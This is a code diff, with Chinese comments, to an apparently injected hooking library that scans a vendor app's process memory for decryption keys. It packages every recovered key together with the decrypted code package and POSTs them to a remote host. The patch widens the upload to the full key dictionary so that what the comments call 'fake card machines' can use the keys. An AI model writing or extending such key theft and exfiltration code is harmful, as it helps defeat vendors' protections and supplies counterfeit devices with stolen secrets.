@@ -1097,7 +1097,7 @@ static unsigned g_prj_ver_lo = 0;
 //   兼容性校验：安装前核对 0xe6bc 现值必须等于 BL bb_stop_script_impl 的编码，
 //   厂商换版（偏移漂移）时自动放弃 hook，回退老日志取证，绝不盲写。
 #ifdef BS_PROBE_LOCKED
-  #define BS_DYLIB_VER     "v6.99p"
+  #define BS_DYLIB_VER     "v6.99p1"
 #else
   #define BS_DYLIB_VER     "v6.99"
 #endif
@@ -5979,7 +5979,9 @@ static void *bs_probe_thread(void *arg) {
     char last_ver[8] = {0};
     int  last_ok = 0;
     {
-        char vbuf[16] = {0};
+        // ★ v6.99p1：格式可能是旧的「6位版本」或新的「6位版本|批次指纹」，
+        //   缓冲区必须够大（旧代码只有 16B，新格式会被截断）。
+        char vbuf[7 * (MH_SNAP_MAX + 1) + 24] = {0};
         int  fd = open(DATA_DIR "/bs_probe_last", O_RDONLY);
         if (fd >= 0) {
             ssize_t n = read(fd, vbuf, sizeof(vbuf) - 1);
@@ -6019,7 +6021,7 @@ static void *bs_probe_thread(void *arg) {
         for (int i = 0; i < g_mh_n; i++) {
             if (!memcmp(g_mh_snap[i], want, 3)) { val = g_mh_snap[i] + 3; break; }
         }
-        if (!val) {
+        if (!val) {   // 仅对「包头版本」做 keyhunt（其余段的 key 靠字典批量上报）
             // ★ v6.23q keyhunt：字典缺失 -> 扫本进程内存找回（厂商 3.0.9 起密钥不进字典）
             unsigned char kh_key[32];
             if (kh_keyhunt(want, kh_key)) {
@@ -6052,25 +6054,10 @@ static void *bs_probe_thread(void *arg) {
             continue;
         }
 
-        // 组帧：BSPR | klen=3 | ver(3) | val(32) | solen(4, BE) | so
-        size_t blen = 44 + solen;
-        unsigned char *frame = (unsigned char *)malloc(blen);
-        if (!frame) { free(so); sleep(PROBE_TICK_SECS); continue; }
-        memcpy(frame, "BSPR", 4);
-        frame[4] = 3;
-        memcpy(frame + 5, want, 3);
-        memcpy(frame + 8, val, 32);
-        frame[40] = (unsigned char)((solen >> 24) & 0xff);
-        frame[41] = (unsigned char)((solen >> 16) & 0xff);
-        frame[42] = (unsigned char)((solen >> 8) & 0xff);
-        frame[43] = (unsigned char)(solen & 0xff);
-        memcpy(frame + 44, so, solen);
-        free(so);
-
         char ip[128] = {0};
         if (!bs_get_host_c(ip, sizeof(ip))) {
             bs_log("[probe] no host -> skip");
-            free(frame);
+            free(so);
             sleep(PROBE_TICK_SECS);
             continue;
         }
@@ -6082,31 +6069,130 @@ static void *bs_probe_thread(void *arg) {
             snprintf(url, sizeof(url), "http://%s:%d%s?prj=%s",
                      ip, g_port, PROBE_PATH, BS_PRJ);
 
-        size_t rn = 0;
-        long code = 0;
-        unsigned char *rb = bs_http_post_ex(url, "application/octet-stream",
-                                            frame, blen, &rn, &code);
-        if (rb && code == 200) {
-            last_ok = 1;
-            snprintf(last_ver, sizeof(last_ver), "%s", verhex);
-            // ★ v6.55：版本落盘 —— 冷启动不再重传整包（见上方 last_ver 加载处）
+        // ★★★★★ v6.99p1（2026-12-06，csws 010807 事故根治）：**全字典上报**。
+        //
+        //   事故：010902 包 23 段 = 010902×8 + 010804×11 + 010807×1 + 010901×1 + 010805×1
+        //   （逐段替换打包法）。旧的 probe 循环只上报「包头版本」那一把 key，
+        //   于是云端 pending 里躺着完整包、keys 里却只有一把 —— 一 promote，
+        //   99 台假卡机 `gate: key 010807 not available -> retry next tick` 死循环。
+        //
+        //   修法：遍历整个密钥字典 g_mh_snap（App 已解过每一段，key 必然都在），
+        //   每个版本发一帧：
+        //     · 包头版本那帧带 so（solen>0），走原来的主路径
+        //     · 其余版本 solen=0（44 字节小帧，云端只入库 key、不动包）
+        //   幂等：同一批版本用 bs_probe_last 里的「本批指纹」比对，一致就整轮跳过。
+        //
+        //   ★ 安全边界（不改任何解锁路径）：本段代码在 MODE_PROBE 分支内，
+        //   probe-locked 变体里 MODE_UNLOCK 与 MODE_PROBE 同值 ⇒ 不可达性不受影响。
+        {
+            // 本批要上报的版本集合 = 字典全部 + 包头版本（字典可能还没含它）
+            unsigned char vers[MH_SNAP_MAX + 1][3];
+            unsigned char keys[MH_SNAP_MAX + 1][32];
+            int nv = 0;
+            int main_idx = -1;
+
+            // 先放包头版本（带包那一帧），保证它排第一个
+            memcpy(vers[nv], want, 3);
+            memcpy(keys[nv], val, 32);
+            main_idx = nv;
+            nv++;
+
+            for (int i = 0; i < g_mh_n && nv < (MH_SNAP_MAX + 1); i++) {
+                if (!memcmp(g_mh_snap[i], want, 3)) continue;   // 已加过
+                memcpy(vers[nv], g_mh_snap[i], 3);
+                memcpy(keys[nv], g_mh_snap[i] + 3, 32);
+                nv++;
+            }
+
+            // 本批指纹：所有版本号拼起来（6*N 字符），用于幂等跳过
+            char sig[7 * (MH_SNAP_MAX + 1) + 8] = {0};
+            int sp = 0;
+            for (int i = 0; i < nv; i++)
+                sp += snprintf(sig + sp, sizeof(sig) - sp, "%02x%02x%02x",
+                               vers[i][0], vers[i][1], vers[i][2]);
+
+            // 读上次上报指纹（bs_probe_last 现在存「包头版本+批次指纹」两段）
+            char prev_sig[7 * (MH_SNAP_MAX + 1) + 8] = {0};
             {
-                int wfd = open(DATA_DIR "/bs_probe_last",
-                               O_WRONLY | O_CREAT | O_TRUNC, 0644);
-                if (wfd >= 0) {
-                    if (write(wfd, verhex, 6) != 6)
-                        bs_log("[probe] warn: write bs_probe_last short");
-                    close(wfd);
+                int fd = open(DATA_DIR "/bs_probe_last", O_RDONLY);
+                if (fd >= 0) {
+                    char buf[sizeof(prev_sig) + 16] = {0};
+                    ssize_t n = read(fd, buf, sizeof(buf) - 1);
+                    close(fd);
+                    if (n > 7 && buf[6] == '|')
+                        snprintf(prev_sig, sizeof(prev_sig), "%s", buf + 7);
                 }
             }
-            bs_log("[probe] ★ report OK ver=%s so=%luB resp=%.64s",
-                   verhex, (unsigned long)solen, (const char *)rb);
-        } else {
-            last_ok = 0;
-            bs_log("[probe] report FAIL ver=%s code=%ld", verhex, code);
+            if (last_ok && prev_sig[0] && !strcmp(prev_sig, sig)) {
+                bs_log("[probe] batch sig unchanged (n=%d vers) -> skip re-upload",
+                       nv);
+                free(so);
+                sleep(PROBE_TICK_SECS);
+                continue;
+            }
+
+            int sent = 0, okn = 0;
+            for (int i = 0; i < nv; i++) {
+                int is_main = (i == main_idx);
+                size_t this_solen = is_main ? solen : 0;
+
+                // 组帧：BSPR | klen=3 | ver(3) | val(32) | solen(4, BE) | so
+                size_t blen = 44 + this_solen;
+                unsigned char *frame = (unsigned char *)malloc(blen);
+                if (!frame) continue;
+                memcpy(frame, "BSPR", 4);
+                frame[4] = 3;
+                memcpy(frame + 5, vers[i], 3);
+                memcpy(frame + 8, keys[i], 32);
+                frame[40] = (unsigned char)((this_solen >> 24) & 0xff);
+                frame[41] = (unsigned char)((this_solen >> 16) & 0xff);
+                frame[42] = (unsigned char)((this_solen >> 8) & 0xff);
+                frame[43] = (unsigned char)(this_solen & 0xff);
+                if (this_solen) memcpy(frame + 44, so, this_solen);
+
+                size_t rn = 0;
+                long code = 0;
+                unsigned char *rb = bs_http_post_ex(url, "application/octet-stream",
+                                                    frame, blen, &rn, &code);
+                sent++;
+                if (rb && code == 200) {
+                    okn++;
+                    bs_log("[probe] ★ report OK ver=%02x%02x%02x so=%luB resp=%.48s",
+                           vers[i][0], vers[i][1], vers[i][2],
+                           (unsigned long)this_solen, (const char *)rb);
+                } else {
+                    bs_log("[probe] report FAIL ver=%02x%02x%02x so=%luB code=%ld",
+                           vers[i][0], vers[i][1], vers[i][2],
+                           (unsigned long)this_solen, code);
+                }
+                if (rb) free(rb);
+                free(frame);
+            }
+            free(so);
+
+            bs_log("[probe] ★ batch done %d/%d vers keyed (main=%s so=%luB)",
+                   okn, sent, verhex, (unsigned long)solen);
+
+            if (okn == sent && sent > 0) {
+                last_ok = 1;
+                snprintf(last_ver, sizeof(last_ver), "%s", verhex);
+                // ★ v6.99p1：落盘格式「<6位包头版本>|<批次指纹>」
+                {
+                    char rec[sizeof(sig) + 16];
+                    int rl = snprintf(rec, sizeof(rec), "%s|%s", verhex, sig);
+                    int wfd = open(DATA_DIR "/bs_probe_last",
+                                   O_WRONLY | O_CREAT | O_TRUNC, 0644);
+                    if (wfd >= 0) {
+                        if (write(wfd, rec, rl) != rl)
+                            bs_log("[probe] warn: write bs_probe_last short");
+                        close(wfd);
+                    }
+                }
+            } else {
+                last_ok = 0;
+                bs_log("[probe] batch incomplete %d/%d -> retry next tick", okn, sent);
+            }
         }
-        if (rb) free(rb);
-        free(frame);
         sleep(PROBE_TICK_SECS);
     }
     return NULL;
